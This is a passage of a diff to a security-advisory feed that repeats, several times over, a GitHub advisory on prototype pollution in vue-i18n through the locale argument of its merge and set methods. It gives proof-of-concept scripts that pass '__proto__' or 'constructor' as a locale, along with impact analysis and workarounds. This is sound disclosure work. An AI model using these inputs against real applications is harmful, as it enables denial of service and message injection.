+// e.g. a locale taken from a URL parameter such as `?lang=__proto__`
+const lang = '__proto__'
+
+console.log('Before Attack: ', JSON.stringify({}.__proto__))
+i18n.global.mergeLocaleMessage(lang, { pollutedKey: 123 })
+console.log('After Attack: ', JSON.stringify({}.__proto__))
+
+delete Object.prototype.pollutedKey
+</code></pre>
+<p><code>mergeDateTimeFormat('__proto__', format)</code> and <code>mergeNumberFormat('__proto__', format)</code> pollute <code>Object.prototype</code> in the same way.</p>
+<p><code>'constructor'</code> with <code>mergeDateTimeFormat()</code>:</p>
+<pre><code class="language-bash">node poc-constructor.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  function
+After Attack:  object
+TypeError: Object.keys is not a function
+</code></pre>
+<pre><code class="language-js">// poc-constructor.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({ legacy: false, locale: 'en', messages: { en: {} } })
+
+// e.g. a locale taken from a URL parameter such as `?lang=constructor`
+const lang = 'constructor'
+
+console.log('Before Attack: ', typeof Object.keys)
+i18n.global.mergeDateTimeFormat(lang, { keys: { year: 'numeric' } })
+console.log('After Attack: ', typeof Object.keys)
+
+try {
+  Object.keys({})
+} catch (error) {
+  console.log(String(error))
+}
+</code></pre>
+<p><code>mergeNumberFormat('constructor', format)</code> has the same effect.</p>
+<p><code>'__proto__'</code> with <code>setLocaleMessage()</code>:</p>
+<pre><code class="language-bash">node poc-set.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  hello
+After Attack:  injected
+</code></pre>
+<pre><code class="language-js">// poc-set.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({
+  legacy: false,
+  locale: 'ja',
+  fallbackLocale: 'en',
+  missingWarn: false,
+  fallbackWarn: false,
+  messages: { en: { hello: 'hello' } }
+})
+
+console.log('Before Attack: ', i18n.global.t('hello'))
+// e.g. a locale taken from a URL parameter such as `?lang=__proto__`
+i18n.global.setLocaleMessage('__proto__', { ja: { hello: 'injected' } })
+console.log('After Attack: ', i18n.global.t('hello'))
+</code></pre>
+<h3 id="impact">Impact</h3>
+<p>Applications are affected when an attacker can control the <code>locale</code> argument of these methods, or the keys of the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> options of <code>useI18n({ useScope: 'global' })</code>. For example, an application that loads messages for the locale in the URL:</p>
+<pre><code class="language-js">// e.g. /:lang/... routes
+const lang = route.params.lang // attacker-controlled
+const messages = await fetch(`/api/messages/${lang}`).then(res =&gt; res.json())
+i18n.global.mergeLocaleMessage(lang, messages)
+</code></pre>
+<ul>
+<li>With <code>'__proto__'</code>, the keys of the merged object end up on <code>Object.prototype</code>, even when the attacker does not control that object. Almost every object in the page inherits them, and during server-side rendering, so does every later request in the same process.</li>
+<li>With <code>'constructor'</code> (<code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code>, and in vue-i18n 7.0.2 to 8.15.2 also <code>mergeLocaleMessage()</code>), the keys of the merged object end up on the global <code>Object</code>. If the attacker also controls that object, they can replace methods such as <code>Object.keys</code> and break the page or the server process.</li>
+<li>With other names, such as <code>'toString'</code>, the keys of the merged object end up on that built-in function. If the attacker also controls that object, they can, for example, shadow <code>Object.prototype.toString.call</code>, which Vue and vue-i18n use, and break the page or the server process.</li>
+<li>With <code>'__proto__'</code>, the setters let the given object supply messages or formats for locales that have none of their own, in every instance that shares the same <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> object. During server-side rendering, this can include later requests from other users.</li>
+</ul>
+<p>Depending on the application and its dependencies, this can lead to denial of service, bypassed checks, or worse through prototype pollution gadgets.</p>
+<h3 id="workarounds">Workarounds</h3>
+<p>If you cannot upgrade yet, for example because you are on v7 to v10 or use <code>vue-i18n-bridge</code>:</p>
+<ul>
+<li>Check the locale against the locales your application supports before passing it to these methods, including <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code>.</li>
+<li>Do not pass untrusted objects as the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> options of <code>useI18n({ useScope: 'global' })</code>.</li>
+</ul>
+<pre><code class="language-js">const SUPPORTED_LOCALES = ['en', 'ja']
+
+if (SUPPORTED_LOCALES.includes(lang)) {
+  i18n.global.mergeLocaleMessage(lang, messages)
+}
+</code></pre>
+<h3 id="patches">Patches</h3>
+<p>TBD: fixed in the v11 and v12 alpha releases of <code>vue-i18n</code>, <code>petite-vue-i18n</code> and <code>@intlify/vue-i18n-core</code>. The fix also covers <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code>.</p>
+<p>v7 to v10 and <code>vue-i18n-bridge</code> are no longer supported and will not be fixed. Please migrate to v11.</p>
+<h3 id="related">Related</h3>
+<ul>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Prototype_Pollution_Prevention_Cheat_Sheet.html">OWASP Prototype Pollution Prevention Cheat Sheet</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/security/advisories/GHSA-hjwq-mjwj-4x6c">GHSA-hjwq-mjwj-4x6c</a> (CVE-2024-52810): prototype pollution in <code>deepCopy()</code> through its source</li>
+</ul>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/intlify/vue-i18n/security/advisories/GHSA-mp7h-j8pr-w35w">https://github.com/intlify/vue-i18n/security/advisories/GHSA-mp7h-j8pr-w35w</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144409">https://nvd.nist.gov/vuln/detail/CVE-2026-144409</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/pull/2681">https://github.com/intlify/vue-i18n/pull/2681</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/commit/0218ce4a9b4d2b67633a8c53cb627a2a625a6c94">https://github.com/intlify/vue-i18n/commit/0218ce4a9b4d2b67633a8c53cb627a2a625a6c94</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/commit/644f9c586e56758731c0ce7b1a52998ad782d6a9">https://github.com/intlify/vue-i18n/commit/644f9c586e56758731c0ce7b1a52998ad782d6a9</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/releases/tag/v11.4.14">https://github.com/intlify/vue-i18n/releases/tag/v11.4.14</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/releases/tag/v12.0.0-alpha.5">https://github.com/intlify/vue-i18n/releases/tag/v12.0.0-alpha.5</a></li>
+<li><a href="https://github.com/advisories/GHSA-mp7h-j8pr-w35w">https://github.com/advisories/GHSA-mp7h-j8pr-w35w</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-mp7h-j8pr-w35w</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-04T21:24:58.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[vue-i18n] Vue I18n: Prototype Pollution via the `locale` argument of `mergeLocaleMessage`, `mergeDateTimeFormat` and `mergeNumberFormat`]]></title>
+        <id>https://github.com/advisories/GHSA-mp7h-j8pr-w35w</id>
+        <link href="https://github.com/advisories/GHSA-mp7h-j8pr-w35w"/>
+        <updated>2026-12-04T21:25:00.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p>In vue-i18n v9 and later, <code>mergeLocaleMessage()</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> look up the entry to merge into with <code>container[locale]</code>. When the locale is the name of a property inherited from <code>Object.prototype</code>, this lookup returns a built-in object, and the methods write into it:</p>
+<ul>
+<li>With <code>'__proto__'</code>, all three methods write into <code>Object.prototype</code>.</li>
+<li>With <code>'constructor'</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into the global <code>Object</code>. A format with a key such as <code>keys</code> replaces <code>Object.keys</code>.</li>
+<li>With the names of most other <code>Object.prototype</code> methods, such as <code>'toString'</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into those built-in functions.</li>
+</ul>
+<p><code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> do not write into built-in objects, but with <code>'__proto__'</code> they replace the prototype of the container: the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> object passed to <code>createI18n()</code> or <code>useI18n()</code>, which vue-i18n uses as is, without copying. The given object then supplies messages or formats for locales that have none of their own, in every instance that uses the same object.</p>
+<p>An application that passes an untrusted value as the locale (for example, one taken from a URL parameter, a cookie or the <code>Accept-Language</code> header) lets an attacker pollute the global prototype chain, modify built-in objects, or inject messages. <code>useI18n({ useScope: 'global' })</code> passes the keys of its <code>messages</code>, <code>datetimeFormats</code> and <code>numberFormats</code> options to these methods as locales, so untrusted keys there (for example, from <code>JSON.parse</code>) have the same effect.</p>
+<p>This affects the methods of the global and local composers (<code>i18n.global</code>, <code>useI18n()</code>) and of the Legacy API <code>VueI18n</code> instance (v9 to v11), in server-side rendering and in the browser. Stable releases of <code>petite-vue-i18n</code> have no datetime or number format APIs, so only <code>mergeLocaleMessage()</code> and <code>setLocaleMessage()</code> with <code>'__proto__'</code> apply there.</p>
+<p>vue-i18n v7 and v8 (for Vue 2) and <code>vue-i18n-bridge</code> are also affected:</p>
+<ul>
+<li>From vue-i18n 7.0.2, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into built-in objects, and so does <code>mergeLocaleMessage()</code> up to 8.15.2.</li>
+<li>From vue-i18n 7.0.0 to 7.6.0, <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> with <code>'__proto__'</code> replace the prototype of the container, as described above. In 7.0.0 and 7.0.1, <code>mergeLocaleMessage()</code> with <code>'__proto__'</code> does the same.</li>
+<li><code>vue-i18n-bridge</code> is affected through <code>mergeDateTimeFormat()</code>, <code>mergeNumberFormat()</code> and the three setters.</li>
+</ul>
+<h3 id="details">Details</h3>
+<p>The three methods look up the object to merge into with <code>container[locale]</code>, and then copy into it (<a href="https://github.com/intlify/vue-i18n/blob/v11.4.13/packages/vue-i18n-core/src/composer.ts#L2532-L2592">composer.ts in v11.4.13</a>):</p>
+<pre><code class="language-ts">function mergeLocaleMessage(locale, message) {
+  _messages.value[locale] = _messages.value[locale] || {}
+  // ...
+  deepCopy(message, _messages.value[locale])
+}
+
+function mergeDateTimeFormat(locale, format) {
+  _datetimeFormats.value[locale] = assign(_datetimeFormats.value[locale] || {}, format)
+  // ...
+}
+
+function mergeNumberFormat(locale, format) {
+  _numberFormats.value[locale] = assign(_numberFormats.value[locale] || {}, format)
+  // ...
+}
+</code></pre>
+<p>The containers are ordinary objects, so <code>container[locale]</code> also finds properties inherited from <code>Object.prototype</code>:</p>
+<ul>
+<li>For <code>'__proto__'</code>, the lookup goes through the <code>__proto__</code> accessor and returns <code>Object.prototype</code>. <code>deepCopy()</code> and <code>assign()</code> (<code>Object.assign</code>) then copy the given keys onto <code>Object.prototype</code>. <code>deepCopy()</code> skips <code>__proto__</code> keys in its source (the fix for CVE-2024-52810), but it does not check its destination.</li>
+<li>For <code>'constructor'</code>, the lookup returns the global <code>Object</code>, and <code>assign()</code> copies the given keys onto it. For <code>'toString'</code>, <code>'valueOf'</code> and most other methods of <code>Object.prototype</code>, it returns that built-in function. When the containers are Vue reactive proxies, as in the browser, Vue 3.2.46 and later return their own wrapper for <code>'hasOwnProperty'</code>, so that name writes into the wrapper instead. <code>mergeLocaleMessage()</code> throws <code>Invalid value</code> for these names, because <code>deepCopy()</code> throws when its destination is not an object.</li>
+</ul>
+<p><code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> assign with <code>container[locale] = value</code>. For <code>'__proto__'</code>, this calls the <code>__proto__</code> setter, which replaces the prototype of the container with the given object. The container is the object the application passed in, so every instance that uses the same object sees the change.</p>
+<p>v7, and v8 up to 8.3.0, merge with <code>Vue.util.extend(this._vm.dateTimeFormats[locale] || {}, format)</code>, and 8.3.1 and later with <code>merge(this._vm.dateTimeFormats[locale] || {}, format)</code> (the same for number formats). Both write into their first argument. From 7.0.2 to 8.15.2, <code>mergeLocaleMessage()</code> also merges into <code>this._vm.messages[locale] || {}</code>; 8.15.3 changed it to merge into a new object. Up to 7.6.0, the setters assign with <code>this._vm.messages[locale] = message</code> and so on; 7.7.0 changed them to <code>this._vm.$set()</code>. <code>vue-i18n-bridge</code> uses the composer above, but its <code>mergeLocaleMessage()</code> passes the call to the vue-i18n v8 instance it wraps before copying, and that instance stores a new object for the locale, so only the other methods are affected.</p>
+<h3 id="poc">PoC</h3>
+<p><code>'__proto__'</code> with <code>mergeLocaleMessage()</code>:</p>
+<pre><code class="language-bash">npm install vue-i18n@11.4.13 vue
+node poc.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  {}
+After Attack:  {"pollutedKey":123}
+</code></pre>
+<pre><code class="language-js">// poc.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({ legacy: false, locale: 'en', messages: { en: {} } })
+
+// e.g. a locale taken from a URL parameter such as `?lang=__proto__`
+const lang = '__proto__'
+
+console.log('Before Attack: ', JSON.stringify({}.__proto__))
+i18n.global.mergeLocaleMessage(lang, { pollutedKey: 123 })
+console.log('After Attack: ', JSON.stringify({}.__proto__))
+
+delete Object.prototype.pollutedKey
+</code></pre>
+<p><code>mergeDateTimeFormat('__proto__', format)</code> and <code>mergeNumberFormat('__proto__', format)</code> pollute <code>Object.prototype</code> in the same way.</p>
+<p><code>'constructor'</code> with <code>mergeDateTimeFormat()</code>:</p>
+<pre><code class="language-bash">node poc-constructor.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  function
+After Attack:  object
+TypeError: Object.keys is not a function
+</code></pre>
+<pre><code class="language-js">// poc-constructor.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({ legacy: false, locale: 'en', messages: { en: {} } })
+
+// e.g. a locale taken from a URL parameter such as `?lang=constructor`
+const lang = 'constructor'
+
+console.log('Before Attack: ', typeof Object.keys)
+i18n.global.mergeDateTimeFormat(lang, { keys: { year: 'numeric' } })
+console.log('After Attack: ', typeof Object.keys)
+
+try {
+  Object.keys({})
+} catch (error) {
+  console.log(String(error))
+}
+</code></pre>
+<p><code>mergeNumberFormat('constructor', format)</code> has the same effect.</p>
+<p><code>'__proto__'</code> with <code>setLocaleMessage()</code>:</p>
+<pre><code class="language-bash">node poc-set.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  hello
+After Attack:  injected
+</code></pre>
+<pre><code class="language-js">// poc-set.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({
+  legacy: false,
+  locale: 'ja',
+  fallbackLocale: 'en',
+  missingWarn: false,
+  fallbackWarn: false,
+  messages: { en: { hello: 'hello' } }
+})
+
+console.log('Before Attack: ', i18n.global.t('hello'))
+// e.g. a locale taken from a URL parameter such as `?lang=__proto__`
+i18n.global.setLocaleMessage('__proto__', { ja: { hello: 'injected' } })
+console.log('After Attack: ', i18n.global.t('hello'))
+</code></pre>
+<h3 id="impact">Impact</h3>
+<p>Applications are affected when an attacker can control the <code>locale</code> argument of these methods, or the keys of the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> options of <code>useI18n({ useScope: 'global' })</code>. For example, an application that loads messages for the locale in the URL:</p>
+<pre><code class="language-js">// e.g. /:lang/... routes
+const lang = route.params.lang // attacker-controlled
+const messages = await fetch(`/api/messages/${lang}`).then(res =&gt; res.json())
+i18n.global.mergeLocaleMessage(lang, messages)
+</code></pre>
+<ul>
+<li>With <code>'__proto__'</code>, the keys of the merged object end up on <code>Object.prototype</code>, even when the attacker does not control that object. Almost every object in the page inherits them, and during server-side rendering, so does every later request in the same process.</li>
+<li>With <code>'constructor'</code> (<code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code>, and in vue-i18n 7.0.2 to 8.15.2 also <code>mergeLocaleMessage()</code>), the keys of the merged object end up on the global <code>Object</code>. If the attacker also controls that object, they can replace methods such as <code>Object.keys</code> and break the page or the server process.</li>
+<li>With other names, such as <code>'toString'</code>, the keys of the merged object end up on that built-in function. If the attacker also controls that object, they can, for example, shadow <code>Object.prototype.toString.call</code>, which Vue and vue-i18n use, and break the page or the server process.</li>
+<li>With <code>'__proto__'</code>, the setters let the given object supply messages or formats for locales that have none of their own, in every instance that shares the same <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> object. During server-side rendering, this can include later requests from other users.</li>
+</ul>
+<p>Depending on the application and its dependencies, this can lead to denial of service, bypassed checks, or worse through prototype pollution gadgets.</p>
+<h3 id="workarounds">Workarounds</h3>
+<p>If you cannot upgrade yet, for example because you are on v7 to v10 or use <code>vue-i18n-bridge</code>:</p>
+<ul>
+<li>Check the locale against the locales your application supports before passing it to these methods, including <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code>.</li>
+<li>Do not pass untrusted objects as the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> options of <code>useI18n({ useScope: 'global' })</code>.</li>
+</ul>
+<pre><code class="language-js">const SUPPORTED_LOCALES = ['en', 'ja']
+
+if (SUPPORTED_LOCALES.includes(lang)) {
+  i18n.global.mergeLocaleMessage(lang, messages)
+}
+</code></pre>
+<h3 id="patches">Patches</h3>
+<p>TBD: fixed in the v11 and v12 alpha releases of <code>vue-i18n</code>, <code>petite-vue-i18n</code> and <code>@intlify/vue-i18n-core</code>. The fix also covers <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code>.</p>
+<p>v7 to v10 and <code>vue-i18n-bridge</code> are no longer supported and will not be fixed. Please migrate to v11.</p>
+<h3 id="related">Related</h3>
+<ul>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Prototype_Pollution_Prevention_Cheat_Sheet.html">OWASP Prototype Pollution Prevention Cheat Sheet</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/security/advisories/GHSA-hjwq-mjwj-4x6c">GHSA-hjwq-mjwj-4x6c</a> (CVE-2024-52810): prototype pollution in <code>deepCopy()</code> through its source</li>
+</ul>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/intlify/vue-i18n/security/advisories/GHSA-mp7h-j8pr-w35w">https://github.com/intlify/vue-i18n/security/advisories/GHSA-mp7h-j8pr-w35w</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144409">https://nvd.nist.gov/vuln/detail/CVE-2026-144409</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/pull/2681">https://github.com/intlify/vue-i18n/pull/2681</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/commit/0218ce4a9b4d2b67633a8c53cb627a2a625a6c94">https://github.com/intlify/vue-i18n/commit/0218ce4a9b4d2b67633a8c53cb627a2a625a6c94</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/commit/644f9c586e56758731c0ce7b1a52998ad782d6a9">https://github.com/intlify/vue-i18n/commit/644f9c586e56758731c0ce7b1a52998ad782d6a9</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/releases/tag/v11.4.14">https://github.com/intlify/vue-i18n/releases/tag/v11.4.14</a></li>
+<li><a href="https://github.com/intlify/vue-i18n/releases/tag/v12.0.0-alpha.5">https://github.com/intlify/vue-i18n/releases/tag/v12.0.0-alpha.5</a></li>
+<li><a href="https://github.com/advisories/GHSA-mp7h-j8pr-w35w">https://github.com/advisories/GHSA-mp7h-j8pr-w35w</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-mp7h-j8pr-w35w</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-04T21:24:58.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[vue-i18n] Vue I18n: Prototype Pollution via the `locale` argument of `mergeLocaleMessage`, `mergeDateTimeFormat` and `mergeNumberFormat`]]></title>
+        <id>https://github.com/advisories/GHSA-mp7h-j8pr-w35w</id>
+        <link href="https://github.com/advisories/GHSA-mp7h-j8pr-w35w"/>
+        <updated>2026-12-04T21:25:00.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p>In vue-i18n v9 and later, <code>mergeLocaleMessage()</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> look up the entry to merge into with <code>container[locale]</code>. When the locale is the name of a property inherited from <code>Object.prototype</code>, this lookup returns a built-in object, and the methods write into it:</p>
+<ul>
+<li>With <code>'__proto__'</code>, all three methods write into <code>Object.prototype</code>.</li>
+<li>With <code>'constructor'</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into the global <code>Object</code>. A format with a key such as <code>keys</code> replaces <code>Object.keys</code>.</li>
+<li>With the names of most other <code>Object.prototype</code> methods, such as <code>'toString'</code>, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into those built-in functions.</li>
+</ul>
+<p><code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> do not write into built-in objects, but with <code>'__proto__'</code> they replace the prototype of the container: the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> object passed to <code>createI18n()</code> or <code>useI18n()</code>, which vue-i18n uses as is, without copying. The given object then supplies messages or formats for locales that have none of their own, in every instance that uses the same object.</p>
+<p>An application that passes an untrusted value as the locale (for example, one taken from a URL parameter, a cookie or the <code>Accept-Language</code> header) lets an attacker pollute the global prototype chain, modify built-in objects, or inject messages. <code>useI18n({ useScope: 'global' })</code> passes the keys of its <code>messages</code>, <code>datetimeFormats</code> and <code>numberFormats</code> options to these methods as locales, so untrusted keys there (for example, from <code>JSON.parse</code>) have the same effect.</p>
+<p>This affects the methods of the global and local composers (<code>i18n.global</code>, <code>useI18n()</code>) and of the Legacy API <code>VueI18n</code> instance (v9 to v11), in server-side rendering and in the browser. Stable releases of <code>petite-vue-i18n</code> have no datetime or number format APIs, so only <code>mergeLocaleMessage()</code> and <code>setLocaleMessage()</code> with <code>'__proto__'</code> apply there.</p>
+<p>vue-i18n v7 and v8 (for Vue 2) and <code>vue-i18n-bridge</code> are also affected:</p>
+<ul>
+<li>From vue-i18n 7.0.2, <code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code> write into built-in objects, and so does <code>mergeLocaleMessage()</code> up to 8.15.2.</li>
+<li>From vue-i18n 7.0.0 to 7.6.0, <code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> with <code>'__proto__'</code> replace the prototype of the container, as described above. In 7.0.0 and 7.0.1, <code>mergeLocaleMessage()</code> with <code>'__proto__'</code> does the same.</li>
+<li><code>vue-i18n-bridge</code> is affected through <code>mergeDateTimeFormat()</code>, <code>mergeNumberFormat()</code> and the three setters.</li>
+</ul>
+<h3 id="details">Details</h3>
+<p>The three methods look up the object to merge into with <code>container[locale]</code>, and then copy into it (<a href="https://github.com/intlify/vue-i18n/blob/v11.4.13/packages/vue-i18n-core/src/composer.ts#L2532-L2592">composer.ts in v11.4.13</a>):</p>
+<pre><code class="language-ts">function mergeLocaleMessage(locale, message) {
+  _messages.value[locale] = _messages.value[locale] || {}
+  // ...
+  deepCopy(message, _messages.value[locale])
+}
+
+function mergeDateTimeFormat(locale, format) {
+  _datetimeFormats.value[locale] = assign(_datetimeFormats.value[locale] || {}, format)
+  // ...
+}
+
+function mergeNumberFormat(locale, format) {
+  _numberFormats.value[locale] = assign(_numberFormats.value[locale] || {}, format)
+  // ...
+}
+</code></pre>
+<p>The containers are ordinary objects, so <code>container[locale]</code> also finds properties inherited from <code>Object.prototype</code>:</p>
+<ul>
+<li>For <code>'__proto__'</code>, the lookup goes through the <code>__proto__</code> accessor and returns <code>Object.prototype</code>. <code>deepCopy()</code> and <code>assign()</code> (<code>Object.assign</code>) then copy the given keys onto <code>Object.prototype</code>. <code>deepCopy()</code> skips <code>__proto__</code> keys in its source (the fix for CVE-2024-52810), but it does not check its destination.</li>
+<li>For <code>'constructor'</code>, the lookup returns the global <code>Object</code>, and <code>assign()</code> copies the given keys onto it. For <code>'toString'</code>, <code>'valueOf'</code> and most other methods of <code>Object.prototype</code>, it returns that built-in function. When the containers are Vue reactive proxies, as in the browser, Vue 3.2.46 and later return their own wrapper for <code>'hasOwnProperty'</code>, so that name writes into the wrapper instead. <code>mergeLocaleMessage()</code> throws <code>Invalid value</code> for these names, because <code>deepCopy()</code> throws when its destination is not an object.</li>
+</ul>
+<p><code>setLocaleMessage()</code>, <code>setDateTimeFormat()</code> and <code>setNumberFormat()</code> assign with <code>container[locale] = value</code>. For <code>'__proto__'</code>, this calls the <code>__proto__</code> setter, which replaces the prototype of the container with the given object. The container is the object the application passed in, so every instance that uses the same object sees the change.</p>
+<p>v7, and v8 up to 8.3.0, merge with <code>Vue.util.extend(this._vm.dateTimeFormats[locale] || {}, format)</code>, and 8.3.1 and later with <code>merge(this._vm.dateTimeFormats[locale] || {}, format)</code> (the same for number formats). Both write into their first argument. From 7.0.2 to 8.15.2, <code>mergeLocaleMessage()</code> also merges into <code>this._vm.messages[locale] || {}</code>; 8.15.3 changed it to merge into a new object. Up to 7.6.0, the setters assign with <code>this._vm.messages[locale] = message</code> and so on; 7.7.0 changed them to <code>this._vm.$set()</code>. <code>vue-i18n-bridge</code> uses the composer above, but its <code>mergeLocaleMessage()</code> passes the call to the vue-i18n v8 instance it wraps before copying, and that instance stores a new object for the locale, so only the other methods are affected.</p>
+<h3 id="poc">PoC</h3>
+<p><code>'__proto__'</code> with <code>mergeLocaleMessage()</code>:</p>
+<pre><code class="language-bash">npm install vue-i18n@11.4.13 vue
+node poc.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  {}
+After Attack:  {"pollutedKey":123}
+</code></pre>
+<pre><code class="language-js">// poc.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({ legacy: false, locale: 'en', messages: { en: {} } })
+
+// e.g. a locale taken from a URL parameter such as `?lang=__proto__`
+const lang = '__proto__'
+
+console.log('Before Attack: ', JSON.stringify({}.__proto__))
+i18n.global.mergeLocaleMessage(lang, { pollutedKey: 123 })
+console.log('After Attack: ', JSON.stringify({}.__proto__))
+
+delete Object.prototype.pollutedKey
+</code></pre>
+<p><code>mergeDateTimeFormat('__proto__', format)</code> and <code>mergeNumberFormat('__proto__', format)</code> pollute <code>Object.prototype</code> in the same way.</p>
+<p><code>'constructor'</code> with <code>mergeDateTimeFormat()</code>:</p>
+<pre><code class="language-bash">node poc-constructor.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  function
+After Attack:  object
+TypeError: Object.keys is not a function
+</code></pre>
+<pre><code class="language-js">// poc-constructor.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({ legacy: false, locale: 'en', messages: { en: {} } })
+
+// e.g. a locale taken from a URL parameter such as `?lang=constructor`
+const lang = 'constructor'
+
+console.log('Before Attack: ', typeof Object.keys)
+i18n.global.mergeDateTimeFormat(lang, { keys: { year: 'numeric' } })
+console.log('After Attack: ', typeof Object.keys)
+
+try {
+  Object.keys({})
+} catch (error) {
+  console.log(String(error))
+}
+</code></pre>
+<p><code>mergeNumberFormat('constructor', format)</code> has the same effect.</p>
+<p><code>'__proto__'</code> with <code>setLocaleMessage()</code>:</p>
+<pre><code class="language-bash">node poc-set.mjs
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Before Attack:  hello
+After Attack:  injected
+</code></pre>
+<pre><code class="language-js">// poc-set.mjs
+import { createI18n } from 'vue-i18n'
+
+const i18n = createI18n({
+  legacy: false,
+  locale: 'ja',
+  fallbackLocale: 'en',
+  missingWarn: false,
+  fallbackWarn: false,
+  messages: { en: { hello: 'hello' } }
+})
+
+console.log('Before Attack: ', i18n.global.t('hello'))
+// e.g. a locale taken from a URL parameter such as `?lang=__proto__`
+i18n.global.setLocaleMessage('__proto__', { ja: { hello: 'injected' } })
+console.log('After Attack: ', i18n.global.t('hello'))
+</code></pre>
+<h3 id="impact">Impact</h3>
+<p>Applications are affected when an attacker can control the <code>locale</code> argument of these methods, or the keys of the <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> options of <code>useI18n({ useScope: 'global' })</code>. For example, an application that loads messages for the locale in the URL:</p>
+<pre><code class="language-js">// e.g. /:lang/... routes
+const lang = route.params.lang // attacker-controlled
+const messages = await fetch(`/api/messages/${lang}`).then(res =&gt; res.json())
+i18n.global.mergeLocaleMessage(lang, messages)
+</code></pre>
+<ul>
+<li>With <code>'__proto__'</code>, the keys of the merged object end up on <code>Object.prototype</code>, even when the attacker does not control that object. Almost every object in the page inherits them, and during server-side rendering, so does every later request in the same process.</li>
+<li>With <code>'constructor'</code> (<code>mergeDateTimeFormat()</code> and <code>mergeNumberFormat()</code>, and in vue-i18n 7.0.2 to 8.15.2 also <code>mergeLocaleMessage()</code>), the keys of the merged object end up on the global <code>Object</code>. If the attacker also controls that object, they can replace methods such as <code>Object.keys</code> and break the page or the server process.</li>
+<li>With other names, such as <code>'toString'</code>, the keys of the merged object end up on that built-in function. If the attacker also controls that object, they can, for example, shadow <code>Object.prototype.toString.call</code>, which Vue and vue-i18n use, and break the page or the server process.</li>
+<li>With <code>'__proto__'</code>, the setters let the given object supply messages or formats for locales that have none of their own, in every instance that shares the same <code>messages</code>, <code>datetimeFormats</code> or <code>numberFormats</code> object. During server-side rendering, this can include later requests from other users.</li>
+</ul>
